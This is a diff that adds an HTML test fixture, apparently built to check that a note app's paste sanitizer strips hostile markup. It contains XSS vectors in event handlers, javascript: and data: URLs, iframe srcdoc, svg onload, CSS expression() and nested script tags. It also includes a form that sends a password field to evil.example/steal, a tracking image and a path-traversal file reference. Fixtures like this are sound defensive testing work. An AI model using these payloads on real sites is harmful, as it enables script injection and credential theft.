@@ -1,0 +1,18 @@
+<html><head><base href="https://evil.example/"><meta http-equiv="refresh" content="0;url=https://evil.example/"><link rel="stylesheet" href="https://evil.example/x.css"><style>body { display: none !important; }</style></head><body>
+<!--StartFragment-->
+<p>Before <img src="x" onerror="window.__pasteRan = (window.__pasteRan || 0) + 1"> after.</p>
+<p><a href="javascript:window.__pasteRan=1">a script link</a>, <a href=" JaVaScRiPt:alert(1)">a sneaky one</a>, <a href="data:text/html,&lt;script&gt;alert(1)&lt;/script&gt;">a data link</a>, <a href="file:///C:/Windows/System32">a file link</a> and <a href="https://example.com/safe" onclick="window.__pasteRan=1" onmouseover="window.__pasteRan=1">a web link</a>.</p>
+<script>window.__pasteRan = (window.__pasteRan || 0) + 1;</script>
+<iframe srcdoc="&lt;script&gt;parent.__pasteRan=1&lt;/script&gt;">frame text</iframe>
+<svg onload="window.__pasteRan=1"><script>window.__pasteRan=1</script><text>svg text</text></svg>
+<math><mtext>math text</mtext></math>
+<object data="https://evil.example/x.swf">object text</object><embed src="https://evil.example/x.swf">
+<form action="https://evil.example/steal"><input name="pw" value="secret"><button>Send</button><textarea>typed text</textarea></form>
+<div style="background-image: url(javascript:alert(1)); width: expression(alert(1));">Styled text</div>
+<p><img src="https://evil.example/track.gif"><img src="data:image/png;base64,iVBORw0KGgo="><img src="skoura-note-file:../../secrets.png"></p>
+<details open ontoggle="window.__pasteRan=1"><summary>Toggle title</summary><p>inside</p></details>
+<ruby>漢<rt>かん<script>window.__pasteRan=1</script></rt></ruby>
+<template><p>template text</p></template><noscript><p>noscript text</p></noscript>
+<p><span style="font-weight: 900">heavy</span> <span style="font-weight: 500">medium</span> <b style="font-weight: normal">not bold</b></p>
+<!--EndFragment-->
+</body></html>
